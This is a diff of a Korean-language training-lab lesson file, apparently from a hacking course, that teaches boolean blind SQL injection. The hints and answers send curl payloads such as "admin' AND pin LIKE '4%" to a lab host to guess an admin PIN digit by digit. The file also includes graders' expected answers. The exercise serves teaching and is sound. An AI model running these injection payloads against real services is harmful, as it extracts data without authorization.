@@ -37,9 +37,9 @@ goals:
         - { type: file_text, path: /home/rookie/yes.txt, equals: "있는 회원입니다." }
     hint:
       direction: "`admin` 뒤에서 따옴표를 닫고 `AND`로 질문을 하나 더 붙인다. '4로 시작한다'는 `pin LIKE '4%'`다. `%`는 '뒤는 아무거나'."
-      command: "`id=admin' AND pin LIKE '4%` — 마지막 따옴표는 서버 것이 닫아 준다."
+      command: '`curl -G --data-urlencode "id=admin'' AND pin LIKE ''4%" hood.lab/exists` 꼴이다. 마지막 따옴표는 서버 것이 닫아 준다.'
       answer:
-        - curl "hood.lab/exists?id=admin' AND pin LIKE '4%" > ~/yes.txt
+        - curl -G --data-urlencode "id=admin' AND pin LIKE '4%" hood.lab/exists > ~/yes.txt
   - id: no
     text: '"admin의 pin이 9로 시작하나?"를 묻고 대답을 ~/no.txt에 저장하기'
     check:
@@ -51,7 +51,7 @@ goals:
       direction: "방금 문장에서 숫자 하나만 바꾼다. 위 화살표를 누르면 직전 명령이 돌아온다."
       command: "`LIKE '9%`로 바꾸고 저장할 파일 이름도 바꾼다."
       answer:
-        - curl "hood.lab/exists?id=admin' AND pin LIKE '9%" > ~/no.txt
+        - curl -G --data-urlencode "id=admin' AND pin LIKE '9%" hood.lab/exists > ~/no.txt
   - id: pin
     text: "admin의 pin 세 자리를 ~/pin.txt에 적기"
     check: { type: file_text, path: /home/rookie/pin.txt, equals: "472" }
@@ -59,8 +59,8 @@ goals:
       direction: "첫 자리는 이미 안다. `40%`, `41%`… '있는 회원'이 나올 때까지 둘째 자리를 묻고, 같은 식으로 셋째 자리를 묻는다. `pin > '450'`처럼 크기를 물어 반씩 좁혀도 된다."
       command: "`id=admin' AND pin LIKE '47%` 로 앞 두 자리를 확인한다. 다 맞히면 `echo 숫자 > 파일`."
       answer:
-        - curl "hood.lab/exists?id=admin' AND pin LIKE '47%"
-        - curl "hood.lab/exists?id=admin' AND pin = '472"
+        - curl -G --data-urlencode "id=admin' AND pin LIKE '47%" hood.lab/exists
+        - curl -G --data-urlencode "id=admin' AND pin = '472" hood.lab/exists
         - echo 472 > ~/pin.txt
 mistakes:
   - {
